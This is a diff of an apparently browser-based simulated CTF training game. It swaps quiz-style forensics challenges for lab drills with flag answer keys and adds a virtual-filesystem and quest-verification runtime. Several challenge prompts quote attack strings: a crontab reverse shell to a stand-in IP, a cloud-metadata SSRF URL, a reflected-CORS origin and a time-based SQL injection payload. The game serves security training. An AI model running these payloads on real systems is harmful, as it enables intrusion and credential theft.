@@ -3969,106 +3969,106 @@
           answers: ['vortex']
         }
       ],
-      // LAYER 2 — Network, Protocol & Web Attack Forensics (6 Hard Challenges)
+      // LAYER 2 — Live Virtual Lab Network, Web & Packet Forensics (6 Un-Googleable Drills)
       [
         {
           id: 'L2-CIDR-07',
           stage: 2,
           topic: 'IPv4 CIDR Broadcast Boundary Calculation',
-          prompt: 'Firewall Segmentation Audit -> What is the exact broadcast IPv4 address of the subnet 192.168.40.64/26?',
-          hint: 'A /26 block spans 64 addresses (network ID + 63 = broadcast address).',
+          prompt: 'Firewall Segmentation Audit -> Run "cat waf_alert.log" and "cidr 192.168.40.64/26" to compute the exact broadcast IPv4 address.',
+          hint: 'Use built-in tool: cidr 192.168.40.64/26',
           answers: ['192.168.40.127']
         },
         {
           id: 'L2-SSRF-08',
           stage: 2,
-          topic: 'Cloud Metadata Exploitation Triage',
-          prompt: 'WAF Alert -> GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ — Name this 4-letter OWASP vulnerability class.',
-          hint: 'Forcing a target server to fetch internal or cloud metadata URLs on the attacker\'s behalf (4-letter acronym).',
-          answers: ['ssrf', 'server-side request forgery', 'server side request forgery']
+          topic: 'Live Cloud Metadata SSRF Lab Probe',
+          prompt: 'Web Lab -> Run "curl -i http://10.10.30.33/fetch?url=http://169.254.169.254/latest/meta-data/" and submit the exposed AuditFlag!',
+          hint: 'Use built-in sandbox curl on 10.10.30.33 and read AuditFlag: FS{...}',
+          answers: ['fs{ssrf_imdsv1_block}']
         },
         {
-          id: 'L2-TCP-09',
+          id: 'L2-PCAP-09',
           stage: 2,
-          topic: 'Stealth TCP Packet Flag Forensics',
-          prompt: 'PCAP Capture -> Inbound TCP probe arrives with FIN, PSH, and URG flags all lit simultaneously — Name this classic stealth Nmap scan type.',
-          hint: 'Named because the packet header flags are "lit up like a holiday tree" (4 letters).',
-          answers: ['xmas', 'xmas scan', 'christmas', 'christmas scan']
+          topic: 'Live Stealth TCP Xmas PCAP Forensics',
+          prompt: 'Packet Capture -> Inspect "pcap syn_xmas.pcap" to locate the [FPU] stealth probe and submit its exact FS{...} tag!',
+          hint: 'Run: pcap syn_xmas.pcap inside TTY0.',
+          answers: ['fs{pcap_xmas_fpu}']
         },
         {
           id: 'L2-CORS-10',
           stage: 2,
-          topic: 'Browser Cross-Origin Credential Leak Audit',
-          prompt: 'Header Audit -> API echoes "Access-Control-Allow-Origin: https://evil.test" paired with "Access-Control-Allow-Credentials: true" — Name this misconfigured 4-letter web policy.',
-          hint: 'Cross-Origin Resource Sharing (4-letter acronym).',
-          answers: ['cors']
+          topic: 'Live Cross-Origin Credential Leak Probe',
+          prompt: 'Web Audit -> Probe "curl -i http://10.10.50.90/api/me" to inspect the reflected CORS headers and submit X-CORS-Audit!',
+          hint: 'Run: curl -i http://10.10.50.90/api/me',
+          answers: ['fs{cors_reflect_creds}']
         },
         {
           id: 'L2-DNS-11',
           stage: 2,
-          topic: 'Passive DNS Origin-IP Leak Forensics',
-          prompt: 'CDN Forensics -> Which 3-letter DNS TXT mail-policy record commonly exposes a hidden origin server IPv4 via "ip4:" directives?',
-          hint: 'Sender Policy Framework (3 letters).',
-          answers: ['spf']
+          topic: 'Live Passive DNS TXT OSINT Extraction',
+          prompt: 'OSINT Lab -> Run "dig mirage.fs.local" and extract the FS{...} flag from the authorized SPF TXT record!',
+          hint: 'Run: dig mirage.fs.local inside TTY0.',
+          answers: ['fs{osint_spf_42}']
         },
         {
-          id: 'L2-BLIND-12',
+          id: 'L2-LOG-12',
           stage: 2,
-          topic: 'Timing-Oracle Injection Forensics',
-          prompt: 'Proxy Log -> GET /item?id=7\' AND SLEEP(5)-- triggered an exact 5.02-second server stall — Name this 4-letter attack class.',
-          hint: 'Time-based database query injection (4-letter acronym).',
-          answers: ['sqli', 'blind sqli', 'sql injection', 'sql-injection']
+          topic: 'Nginx Access Log Blind-SQLi Correlation',
+          prompt: 'Log Hunt -> Search "/var/log/nginx/access.log" with "grep SLEEP /var/log/nginx/access.log" and submit its FS{...} tag!',
+          hint: 'Run: grep SLEEP /var/log/nginx/access.log',
+          answers: ['fs{blind_sqli_5018}']
         }
       ],
-      // LAYER 3 — Linux Kernel, Binary Signatures & DFIR Correlation (6 Hard Challenges)
+      // LAYER 3 — Live Host Forensics, Stego, Reversing & Binary Defense (6 Un-Googleable Drills)
       [
         {
-          id: 'L3-SUID-13',
+          id: 'L3-PROC-13',
           stage: 3,
-          topic: 'Linux Special-Bit Privilege Escalation Audit',
-          prompt: 'Host Audit -> What 4-digit chmod octal mode represents "-rwsr-xr-x" (SUID bit enabled + 755)?',
-          hint: 'Special prefix bit SUID = 4, SGID = 2, Sticky = 1, followed by owner/group/other octal digits.',
-          answers: ['4755']
+          topic: 'Live Rogue Beacon Process Hunt',
+          prompt: 'Host IR -> Run "ps aux" to find the rogue .xmr_beacon process burning CPU and submit its --tag FS{...} flag!',
+          hint: 'Run: ps aux and inspect PID 4821.',
+          answers: ['fs{beacon_pid_4821}']
         },
         {
-          id: 'L3-ELF-14',
+          id: 'L3-STEGO-14',
           stage: 3,
-          topic: 'Disguised Binary Magic-Bytes Carving',
-          prompt: 'DFIR Carving -> A suspicious file named "invoice.jpg" begins with hex magic bytes "7F 45 4C 46" — Name this 3-letter Linux executable format.',
-          hint: 'ASCII bytes 0x45 0x4C 0x46 spell out the 3-letter format name.',
-          answers: ['elf']
+          topic: 'PNG Trailer File Carving (binwalk)',
+          prompt: 'Stego Lab -> Run "binwalk hud_trailer.png" to carve the hidden archive appended after IEND and submit the FS{...} flag!',
+          hint: 'Run: binwalk hud_trailer.png',
+          answers: ['fs{png_iend_carved}']
         },
         {
-          id: 'L3-ZIP-15',
+          id: 'L3-REV-15',
           stage: 3,
-          topic: 'Exfiltration Blob File-Signature Analysis',
-          prompt: 'Memory Forensics -> Carved staging artifact starts with magic bytes "50 4B 03 04" ("PK..") — Name this 3-letter archive format.',
-          hint: 'Phil Katz\'s famous 3-letter compressed archive container.',
-          answers: ['zip']
+          topic: 'Static ELF64 Math Reverse Engineering',
+          prompt: 'Reversing Lab -> Inspect "decompile license_check.elf" and solve (x * 3) + 42 == 357 — submit FS{REV_MATH_<x>}!',
+          hint: 'Run: decompile license_check.elf -> (357 - 42) / 3 = 105.',
+          answers: ['fs{rev_math_105}', '105']
         },
         {
           id: 'L3-CRON-16',
           stage: 3,
-          topic: 'Linux Cron Persistence & C2 Triage',
-          prompt: 'SIEM Alert -> /etc/crontab contains "*/5 * * * * root bash -i >& /dev/tcp/198.51.100.4/4444 0>&1" — Name this 2-word outbound C2 access technique.',
-          hint: 'Instead of the attacker connecting in, the compromised host initiates a shell session back outward (2 words).',
-          answers: ['reverse shell', 'revshell', 'reverse-shell']
+          topic: 'Live Cron Persistence Payload Decoding',
+          prompt: 'DFIR Hunt -> Inspect "cat /etc/cron.d/sys_health_sync" and Base64-decode the hidden echo token via "b64dec"!',
+          hint: 'Chain: cat /etc/cron.d/sys_health_sync -> b64dec <token>',
+          answers: ['fs{cron_persist_4444}']
         },
         {
-          id: 'L3-HASH-17',
+          id: 'L3-PWN-17',
           stage: 3,
-          topic: 'Weak Cryptographic Digest Forensics',
-          prompt: 'Credential Audit -> Legacy dump contains 32-hex-char unsalted digests (128-bit, e.g. 5f4dcc3b5aa765d61d8327deb882cf99) cracked in milliseconds — Name this broken 3-character hash.',
-          hint: 'Ronald Rivest\'s broken 128-bit Message Digest algorithm (3 characters).',
-          answers: ['md5']
+          topic: 'Binary Mitigation Checksec Audit',
+          prompt: 'Binary Defense -> Run "checksec legacy_auth.elf" to inspect its disabled mitigations and submit its AUDIT_FLAG!',
+          hint: 'Run: checksec legacy_auth.elf',
+          answers: ['fs{checksec_no_canary_nx}']
         },
         {
-          id: 'L3-FW-18',
+          id: 'L3-OSINT-18',
           stage: 3,
-          topic: 'Top-Down Firewall Rule Shadowing Audit',
-          prompt: 'Firewall Review -> In top-down first-match order: Rule #1 = "ALLOW TCP 22 ANY", Rule #2 = "DROP TCP 22 ANY". Will an external SSH packet be "allow" or "drop"?',
-          hint: 'First-match rule chains stop evaluating the moment an earlier rule matches.',
-          answers: ['allow', 'allowed', 'accept', 'accepted']
+          topic: 'TLS Certificate Transparency SAN Pivot',
+          prompt: 'OSINT Lab -> Inspect "tls-cert lab-vault-01.fs.local" to uncover the hidden staging SAN flag!',
+          hint: 'Run: tls-cert lab-vault-01.fs.local',
+          answers: ['fs{ct_san_9941}']
         }
       ]
     ];
@@ -4337,7 +4337,7 @@
       ]
     };
 
-    // 12 Original Virtual Cyber-Range Lab Machines (HackTheBox + HackerOne + CTF Inspired — 100% Ethical Defensive Labs!)
+    // 12 Original FS-OS Cyber-Range Virtual Lab Machines (100% Original Ethical Defensive Labs!)
     const LAB_VPN_KEY = 'fs_lab_vpn_v1';
     function loadLabVpnState() {
       try {
@@ -4487,6 +4487,98 @@
         ]
       }
     ];
+
+    /* ==================== INTERACTIVE VIRTUAL LINUX, NETWORK & 9-CATEGORY CTF LAB RUNTIME ==================== */
+    const VLAB_NOTES_KEY = 'fs_vlab_notes_v1';
+    function createFreshVlabState() {
+      const src = global.FS_VLAB_SANDBOX || {};
+      const clonedFiles = {};
+      Object.entries(src.files || {}).forEach(([k, v]) => {
+        clonedFiles[k] = { mode: v.mode || '0644', owner: v.owner || 'analyst', lines: [...(v.lines || [])] };
+      });
+      // Merge any legacy CTF_SANDBOX_FILES not already present
+      Object.entries(CTF_SANDBOX_FILES || {}).forEach(([fn, lines]) => {
+        const p = `/lab/evidence/${fn}`;
+        if (!clonedFiles[p]) clonedFiles[p] = { mode: '0444', owner: 'ctf', lines: [...lines] };
+      });
+      let savedNotes = [];
+      try {
+        const nRaw = global.localStorage && global.localStorage.getItem(VLAB_NOTES_KEY);
+        if (nRaw) { const arr = JSON.parse(nRaw); if (Array.isArray(arr)) savedNotes = arr.slice(0, 60); }
+      } catch (_e) { /* ignore */ }
+      return {
+        cwd: src.defaultCwd || '/home/analyst',
+        files: clonedFiles,
+        procs: (src.procs || []).map((p) => ({ ...p })),
+        sockets: (src.sockets || []).map((s) => ({ ...s })),
+        blockedIps: new Set(),
+        patched: new Set(),
+        isolatedHosts: new Set(),
+        notes: savedNotes
+      };
+    }
+    let vlabState = createFreshVlabState();
+
+    function formatOctalToSymbolic(oct) {
+      const s = String(oct || '0644').padStart(4, '0').slice(-4);
+      const sp = Number(s[0]) || 0;
+      const tri = (d, sb, sc) => ((d & 4) ? 'r' : '-') + ((d & 2) ? 'w' : '-') + (sb ? ((d & 1) ? sc : sc.toUpperCase()) : ((d & 1) ? 'x' : '-'));
+      return `-${tri(Number(s[1]) || 0, sp & 4, 's')}${tri(Number(s[2]) || 0, sp & 2, 's')}${tri(Number(s[3]) || 0, sp & 1, 't')}`;
+    }
+
+    function normalizeVlabPath(rawIn) {
+      let s = String(rawIn || '').trim().replace(/^["']|["']$/g, '').replace(/\\/g, '/');
+      if (!s || s === '~') return '/home/analyst';
+      if (s.startsWith('~/')) s = `/home/analyst/${s.slice(2)}`;
+      else if (s.startsWith('$HOME/')) s = `/home/analyst/${s.slice(6)}`;
+      else if (!s.startsWith('/')) s = `${vlabState.cwd === '/' ? '' : vlabState.cwd}/${s}`;
+      const segs = [];
+      s.split('/').forEach((seg) => {
+        if (!seg || seg === '.') return;
+        if (seg === '..') segs.pop();
+        else segs.push(seg);
+      });
+      return `/${segs.join('/')}`;
+    }
+
+    function resolveVlabFile(rawIn) {
+      const clean = String(rawIn || '').trim().replace(/^["']|["']$/g, '');
+      if (!clean) return null;
+      const direct = normalizeVlabPath(clean);
+      if (vlabState.files[direct]) return { path: direct, entry: vlabState.files[direct] };
+      // Check /lab/evidence/<basename> and exact basename match across virtual tree
+      const base = clean.replace(/^.*\//, '').toLowerCase();
+      const evPath = `/lab/evidence/${base}`;
+      if (vlabState.files[evPath]) return { path: evPath, entry: vlabState.files[evPath] };
+      const matchedKey = Object.keys(vlabState.files).find((k) => k.toLowerCase() === direct.toLowerCase() || k.toLowerCase().endsWith(`/${base}`));
+      if (matchedKey) return { path: matchedKey, entry: vlabState.files[matchedKey] };
+      return null;
+    }
+
+    function listVlabDirectory(dirRaw) {
+      const dir = dirRaw ? normalizeVlabPath(dirRaw) : vlabState.cwd;
+      const prefix = dir === '/' ? '/' : `${dir}/`;
+      const dirs = new Set();
+      const files = [];
+      Object.entries(vlabState.files).forEach(([fp, entry]) => {
+        if (!fp.startsWith(prefix)) return;
+        const rel = fp.slice(prefix.length);
+        if (!rel) return;
+        if (rel.includes('/')) {
+          dirs.add(rel.split('/')[0]);
+        } else {
+          files.push({ name: rel, path: fp, entry });
+        }
+      });
+      return { dir, dirs: [...dirs].sort(), files: files.sort((a, b) => a.name.localeCompare(b.name)) };
+    }
+
+    function isVlabDir(dirPath) {
+      const norm = normalizeVlabPath(dirPath);
+      if (norm === '/') return true;
+      const prefix = `${norm}/`;
+      return Object.keys(vlabState.files).some((fp) => fp.startsWith(prefix));
+    }
 
     const CTF_STATE_KEY = 'fs_ctf_100_state_v2';
     function countSolvedByTier(solvedList) {
@@ -5743,17 +5835,128 @@
       }
     };
 
+    /* ==================== UNIFIED QUEST COMPLETION & LIVE-ACTION AUTO-VERIFICATION ENGINE ==================== */
+    function completeActiveCtfQuest(targetQuest, viaLabel, rawCmd, isProactive) {
+      if (!targetQuest) return false;
+      const alreadyDone = ctfQuestState.solvedQuests.includes(targetQuest.id);
+      const prevRank = ctfQuestState.rank;
+      const nowIso = new Date().toISOString();
+      if (!ctfQuestState.startedAt) ctfQuestState.startedAt = nowIso;
+      if (!alreadyDone) {
+        ctfQuestState.solvedQuests.push(targetQuest.id);
+        if (!ctfQuestState.solvedMeta) ctfQuestState.solvedMeta = {};
+        ctfQuestState.solvedMeta[targetQuest.id] = { ts: nowIso, via: viaLabel || 'flag' };
+        ctfQuestState.xp += targetQuest.xp;
+        ctfQuestState.rank = computeCtfRank(ctfQuestState.solvedQuests, ctfQuestState.xp);
+        if (ctfQuestState.solvedQuests.length >= CTF_QUEST_CHAIN.length && !ctfQuestState.completedAt) {
+          ctfQuestState.completedAt = nowIso;
+        }
+      }
+      const rankedUp = ctfQuestState.rank > prevRank;
+      const activeBefore = getActiveQuest();
+      const shouldHop = !isProactive || (activeBefore && activeBefore.id === targetQuest.id);
+      const nextQ = shouldHop
+        ? (findNextUnsolvedQuest(targetQuest.tier, targetQuest.num) || findNextUnsolvedQuest('', targetQuest.num))
+        : null;
+      if (nextQ) ctfQuestState.activeQuestNum = nextQ.num;
+      saveCtfQuestState();
+      syncCtfLeaderboardProfile();
+      playHudSfx('tty-auth-ok');
+      reportTerminalProbe(rawCmd || viaLabel, ctfQuestState.rank >= 3 && prevRank < 3 ? 'CHALLENGE_SOLVED' : 'CHALLENGE_STAGE_CLEARED', {
+        challengeId: targetQuest.id,
+        challengeTopic: targetQuest.title,
+        challengeStage: ctfQuestState.rank
+      });
+      if (viaLabel && viaLabel !== 'flag') {
+        printLine(`[⚡ LIVE OPERATION VERIFIED // ${targetQuest.id} • ${targetQuest.category || targetQuest.domain}] Executed: "${rawCmd}"`, 'ok');
+        printLine(`[✓ FLAG CAPTURED AUTOMATICALLY] ${(targetQuest.answers && targetQuest.answers[0] || '').toUpperCase()} • +${targetQuest.xp} XP! (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} Solved • ${ctfQuestState.xp.toLocaleString()}/${CTF_TOTAL_XP_POOL.toLocaleString()} XP)`, 'ok');
+      } else {
+        printLine(
+          alreadyDone
+            ? `[✓ ALREADY SOLVED // ${targetQuest.id}] Permanently marked SOLVED (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} • ${ctfQuestState.xp} XP).`
+            : `[✓ SOLVED // ${targetQuest.id} • ${targetQuest.tierLabel} • ${targetQuest.category || targetQuest.domain}] +${targetQuest.xp} XP! (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} Solved • ${ctfQuestState.xp.toLocaleString()}/${CTF_TOTAL_XP_POOL.toLocaleString()} XP)`,
+          'ok'
+        );
+      }
+      if (targetQuest.lesson) {
+        printLine(`[CAREER TAKEAWAY] ${targetQuest.lesson}`, 'sys');
+      }
+      if (rankedUp) {
+        const newDef = CTF_RANK_DEFS[ctfQuestState.rank];
+        printLine(`[★ RANK ELEVATION ★] Promoted to ${newDef.title}! Unlocked: ${newDef.unlock}`, 'ok');
+      }
+      if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
+      if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
+
+      const milestoneTwist = !alreadyDone && FS_PLOT_TWISTS.find((t) => t.atSolved === ctfQuestState.solvedQuests.length && !(ctfQuestState.solvedTwists || []).includes(t.id));
+      if (milestoneTwist) {
+        printPlotTwistAlert(milestoneTwist, true);
+      }
+
+      if (ctfQuestState.solvedQuests.length >= CTF_QUEST_CHAIN.length || ctfQuestState.rank >= 9) {
+        if (getTerminalRole() !== 'admin' && getTerminalRole() !== 'user') setTerminalRole('user');
+        try {
+          global.dispatchEvent(new CustomEvent('fs:terminal-auth-changed', {
+            detail: { unlocked: isTerminalAuthorized(), fullWorldUnlocked: true, viewerUnlocked: true, role: getTerminalRole() || 'user' }
+          }));
+        } catch (_e) { /* ignore */ }
+        printLine(`[★ CISO GRANDMASTER WHITE-HAT ★] You conquered ALL ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} Arena Missions (${CTF_TOTAL_XP_POOL.toLocaleString()} XP)!`, 'ok');
+        printLine('[🌍 FULL WORLD ACCESS UNLOCKED] Real-Time Global Cyber Warfare, Live Attacked Websites, Passive OSINT & 3D Threat Globe are now FULLY OPEN! Type "world" or click the WORLD tab!', 'access');
+      } else if (ctfQuestState.rank >= 3 && getTerminalRole() !== 'user' && getTerminalRole() !== 'admin') {
+        grantVisitorClearance('Rank 3 Achieved — Sector Mirage & World Preview Unlocked', true);
+      } else if (nextQ && !milestoneTwist) {
+        const modeTag = nextQ.missionType === 'live-action' ? '⚡ LIVE ACTION (NO FLAG NEEDED)' : '🎯 LAB CTF';
+        printLine(`[AUTO-HOP -> ${nextQ.id} // ${nextQ.tierLabel} • ${nextQ.category || nextQ.domain} • ${modeTag} • +${nextQ.xp} XP] ${nextQ.title}`, 'access');
+        printLine(`TASK: ${nextQ.prompt}`, 'sys');
+        printLine(
+          nextQ.missionType === 'live-action'
+            ? 'ACTION: Investigate in TTY0 and run the real operational command directly — auto-captures flag!'
+            : 'LAB   : Investigate with nmap/dirb/curl/pcap/dig/cat/grep/exiftool/objdump/checksec/codec, then "flag <FS{...}>".',
+          'dim'
+        );
+      }
+      return true;
+    }
+
+    function tryAutoVerifyLiveAction(rawCmd) {
+      const cmdClean = String(rawCmd || '').trim().replace(/\s+/g, ' ');
+      if (!cmdClean) return false;
+      const activeQ = getActiveQuest();
+      const solvedSet = new Set(ctfQuestState.solvedQuests);
+      const matchesQuest = (q) => {
+        if (!q || !Array.isArray(q.actionPatterns) || !q.actionPatterns.length) return false;
+        return q.actionPatterns.some((pat) => {
+          try { return new RegExp(pat, 'i').test(cmdClean); } catch (_e) { return false; }
+        });
+      };
+      // 1. Check active quest first
+      if (activeQ && isQuestUnlocked(activeQ) && !solvedSet.has(activeQ.id) && matchesQuest(activeQ)) {
+        return completeActiveCtfQuest(activeQ, 'live-action', cmdClean, false);
+      }
+      // 2. Check proactive live hardening/remediation for any other unlocked unsolved live-action mission!
+      const proactiveQ = CTF_QUEST_CHAIN.find((q) => isQuestUnlocked(q) && !solvedSet.has(q.id) && matchesQuest(q));
+      if (proactiveQ) {
+        return completeActiveCtfQuest(proactiveQ, 'live-action', cmdClean, true);
+      }
+      return false;
+    }
+
     function printSingleQuestBrief(q) {
       if (!q) return;
       const solved = ctfQuestState.solvedQuests.includes(q.id);
+      const modeTag = q.missionType === 'live-action' ? '⚡ LIVE ACTION' : '🎯 LAB CTF';
+      const catTag = q.category || q.domain || 'Misc';
+      const feelTag = q.difficultyFeel || 'Tactical';
       printLine('====================================================================', 'dim');
-      printLine(`[${q.id} // ${q.tierLabel} • ${q.domain} • +${q.xp} XP] ${q.title}${solved ? ' [✓ SOLVED]' : ''}`, solved ? 'ok' : 'access');
+      printLine(`[${q.id} // ${q.tierLabel} (${feelTag}) • ${catTag} • ${modeTag} • +${q.xp} XP] ${q.title}${solved ? ' [✓ SOLVED]' : ''}`, solved ? 'ok' : 'access');
       printLine(`TASK   : ${q.prompt}`, 'sys');
       if (solved) {
         const nextU = findNextUnsolvedQuest('', q.num);
         printLine(`[✓ ALREADY SOLVED — NO NEED TO RETAKE] You already mastered ${q.id} (+${q.xp} XP).${nextU ? ` Type "hop next" to jump to ${nextU.id} (${nextU.title})!` : ''}`, 'ok');
+      } else if (q.missionType === 'live-action') {
+        printLine(`SOLVE  : Execute the real Linux/Defense command directly in TTY0 (auto-captures flag — NO "flag" needed!) • Hint: "hint" • Hop: "hop next"`, 'ok');
       } else {
-        printLine(`SUBMIT : flag <answer>  •  Hint: "hint"  •  Codec Lab: "codec"  •  Hop: "hop next"`, 'dim');
+        printLine(`SUBMIT : flag <FS{...}>  •  Hint: "hint"  •  Codec Lab: "codec"  •  Notes: "notes"  •  Hop: "hop next"`, 'dim');
       }
       printLine('====================================================================', 'dim');
     }
@@ -5768,19 +5971,33 @@
       let pageNum = 1;
       if (['easy', 'normal', 'hard', 'elite'].includes(raw)) {
         tierFilter = raw;
+      } else if (raw === 'medium') {
+        tierFilter = 'normal';
+      } else if (raw === 'live' || raw === 'action' || raw === 'live-action') {
+        const liveList = CTF_QUEST_CHAIN.filter((q) => q.missionType === 'live-action');
+        printLine(`=== ⚡ LIVE-ACTION TERMINAL MISSIONS (${liveList.length} Direct-Command Operations — NO "flag" needed!) ===`, 'ok');
+        liveList.slice(0, 18).forEach((q) => {
+          const done = solvedSet.has(q.id);
+          const open = isQuestUnlocked(q);
+          const b = done ? '[✓]' : (!open ? `[🔒R${q.reqRank}]` : '[⚡]');
+          printLine(`  ${b} #${String(q.num).padStart(3, '0')} [${q.tierLabel.padEnd(6)}] [${(q.category || '').padEnd(10)}] ${q.title} (+${q.xp}XP)`, done ? 'ok' : (open ? 'sys' : 'dim'));
+        });
+        printLine('Jump to any mission: "hop <number>" (e.g. "hop 9" or "hop 21")', 'dim');
+        return;
       } else if (/^\d+$/.test(raw)) {
         pageNum = Math.max(1, Number(raw));
       } else if (raw && raw !== 'all') {
-        const byDomain = CTF_QUEST_CHAIN.filter((q) => q.domain.toLowerCase().includes(raw) || q.title.toLowerCase().includes(raw));
+        const byDomain = CTF_QUEST_CHAIN.filter((q) => (q.category || '').toLowerCase().includes(raw) || q.domain.toLowerCase().includes(raw) || q.title.toLowerCase().includes(raw));
         if (byDomain.length) {
-          printLine(`=== MATCHING CTF QUESTS ("${raw}" • ${byDomain.length} found) ===`, 'ok');
-          byDomain.slice(0, 15).forEach((q) => {
+          printLine(`=== MATCHING CTF MISSIONS ("${raw}" • ${byDomain.length} found) ===`, 'ok');
+          byDomain.slice(0, 18).forEach((q) => {
             const done = solvedSet.has(q.id);
             const open = isQuestUnlocked(q);
-            const b = done ? '[✓]' : (!open ? `[🔒R${q.reqRank}]` : (active && active.id === q.id ? '[►]' : '[○]'));
-            printLine(`  ${b} #${String(q.num).padStart(3, '0')} [${q.tierLabel.padEnd(6)}] ${q.title} (+${q.xp}XP • ${q.domain})`, done ? 'ok' : (open ? 'sys' : 'dim'));
+            const mIcon = q.missionType === 'live-action' ? '⚡' : '🎯';
+            const b = done ? '[✓]' : (!open ? `[🔒R${q.reqRank}]` : (active && active.id === q.id ? '[►]' : `[${mIcon}]`));
+            printLine(`  ${b} #${String(q.num).padStart(3, '0')} [${q.tierLabel.padEnd(6)}] [${(q.category || q.domain).slice(0, 12).padEnd(12)}] ${q.title} (+${q.xp}XP)`, done ? 'ok' : (open ? 'sys' : 'dim'));
           });
-          printLine('Jump to any unlocked quest: "hop <number>" (e.g. "hop 12")', 'dim');
+          printLine('Jump to any unlocked quest: "hop <number>" (e.g. "hop 211") • View all 9 categories: "path"', 'dim');
           return;
         }
       }
@@ -5796,20 +6013,22 @@
       const slice = list.slice((pageNum - 1) * perPage, pageNum * perPage);
 
       printLine('====================================================================', 'dim');
-      printLine(`[${CTF_QUEST_CHAIN.length}-QUEST CTF ARENA] ${CTF_RANKS[ctfQuestState.rank]} • ${ctfQuestState.xp}/${CTF_TOTAL_XP_POOL} XP (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} SOLVED)`, 'ok');
+      printLine(`[${CTF_QUEST_CHAIN.length}-MISSION FS-OS CTF ARENA] ${CTF_RANKS[ctfQuestState.rank]} • ${ctfQuestState.xp.toLocaleString()}/${CTF_TOTAL_XP_POOL.toLocaleString()} XP (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} SOLVED)`, 'ok');
       printLine(`TIERS : EASY ${tc.easy}/${CTF_TIER_TOTALS.easy} (R0) | NORMAL ${tc.normal}/${CTF_TIER_TOTALS.normal} (R2) | HARD ${tc.hard}/${CTF_TIER_TOTALS.hard} (R4) | ELITE ${tc.elite}/${CTF_TIER_TOTALS.elite} (R6)`, 'sys');
-      printLine(`VIEW  : ${tierFilter ? tierFilter.toUpperCase() : `ALL ${CTF_QUEST_CHAIN.length} QUESTS`} — Page ${pageNum}/${totalPages} (use "quests <1-${totalPages}>" or "quests easy|normal|hard|elite")`, 'dim');
+      printLine('CATS  : quests web | crypto | forensics | osint | reversing | pwn | stego | misc | mobile | live', 'access');
+      printLine(`VIEW  : ${tierFilter ? tierFilter.toUpperCase() : `ALL ${CTF_QUEST_CHAIN.length} MISSIONS`} — Page ${pageNum}/${totalPages} (use "quests <1-${totalPages}>" or "path" for Beginner Path)`, 'dim');
       slice.forEach((q) => {
         const done = solvedSet.has(q.id);
         const open = isQuestUnlocked(q);
         const isCur = active && active.id === q.id;
-        const badge = done ? '[✓ SOLVED]' : (!open ? `[🔒 R${q.reqRank} ]` : (isCur ? '[► ACTIVE]' : '[○ OPEN  ]'));
-        printLine(`  ${badge} #${String(q.num).padStart(3, '0')} [${q.tierLabel.padEnd(6)}] ${q.title} (${q.domain} • +${q.xp}XP)`, done ? 'ok' : (isCur ? 'access' : (open ? 'sys' : 'dim')));
+        const mIcon = q.missionType === 'live-action' ? '⚡LIVE' : '🎯CTF ';
+        const badge = done ? '[✓ SOLVED]' : (!open ? `[🔒 R${q.reqRank} ]` : (isCur ? '[► ACTIVE]' : `[${mIcon} ]`));
+        printLine(`  ${badge} #${String(q.num).padStart(3, '0')} [${q.tierLabel.padEnd(6)}] [${(q.category || '').slice(0, 10).padEnd(10)}] ${q.title} (+${q.xp}XP)`, done ? 'ok' : (isCur ? 'access' : (open ? 'sys' : 'dim')));
       });
       if (active) {
         printLine(`ACTIVE #${String(active.num).padStart(3, '0')} -> ${active.prompt}`, 'access');
       }
-      printLine(`HOP ANYTIME: "hop <1-${CTF_QUEST_CHAIN.length}>" | "hop next" | "hop easy|normal|hard|elite" | "tracks" | "flag <ans>"`, 'dim');
+      printLine(`HOP ANYTIME: "hop <1-${CTF_QUEST_CHAIN.length}>" | "hop next" | "path" | "notes" | "tools"`, 'dim');
       printLine('====================================================================', 'dim');
     }
 
@@ -5971,16 +6190,16 @@
       if (cmd === 'vpn-guide' || cmd === 'vpnguide' || cmd === 'vpn-help') {
         playHudSfx('tty-exec');
         printLine('====================================================================', 'dim');
-        printLine('🔐 LAB VPN SETUP GUIDE // WIREGUARD & OPENVPN CYBER-RANGE ACCESS', 'ok');
-        printLine('  WHY VPN? Ethical HackTheBox-style Cyber-Range VMs (10.10.0.0/16) live', 'sys');
-        printLine('  on an isolated private network so your training traffic stays 100% safe.', 'sys');
+        printLine('🔐 LAB VPN SETUP GUIDE // FS-OS CYBER-RANGE WIREGUARD & OPENVPN ACCESS', 'ok');
+        printLine('  WHY VPN? Ethical FS-OS Cyber-Range VMs (10.10.0.0/16) operate inside', 'sys');
+        printLine('  an isolated private training subnet so all lab exercises stay 100% legal & safe.', 'sys');
         printLine('  STEP 1: Generate a split-tunnel config:  "vpn-gen wireguard" OR "vpn-gen openvpn"', 'access');
         printLine('  STEP 2: Inspect [Interface] Address=10.10.24.14/32, DNS=10.10.24.1 &', 'sys');
         printLine('          [Peer] Endpoint=lab-gw.fs.local:51820, AllowedIPs=10.10.0.0/16', 'sys');
         printLine('  STEP 3: On real Linux / CyberDeckOS: chmod 600 /etc/wireguard/wg0.conf && sudo wg-quick up wg0', 'sys');
         printLine('  STEP 4: Connect live right now via: "vpn-connect wg0" (or V-Display -> VPN / WG App!)', 'ok');
         printLine('  STEP 5: Once connected, unlock ALL 12 Virtual Lab VMs ("boxes", "scan lab-vpn-02", or V-Display CyberRange Lab)!', 'ok');
-        printLine('  BONUS : Solve VPN & Virtual Lab Challenges CTF-201..CTF-210 ("hop 201")!', 'warn');
+        printLine('  BONUS : Conquer Live VPN & Virtual Lab Missions CTF-201..CTF-210 ("hop 201")!', 'warn');
         printLine('====================================================================', 'dim');
         return true;
       }
@@ -6014,6 +6233,7 @@
           printLine('# Bring up on Linux: chmod 600 /etc/wireguard/wg0.conf && sudo wg-quick up wg0', 'dim');
           printLine('NEXT: Run "vpn-connect wg0" (or open V-Display -> VPN / WG App) to connect to all 12 Lab VMs!', 'ok');
         }
+        tryAutoVerifyLiveAction(cleaned);
         return true;
       }
       if (cmd === 'vpn-connect' || cmd === 'wg-quick') {
@@ -6024,6 +6244,7 @@
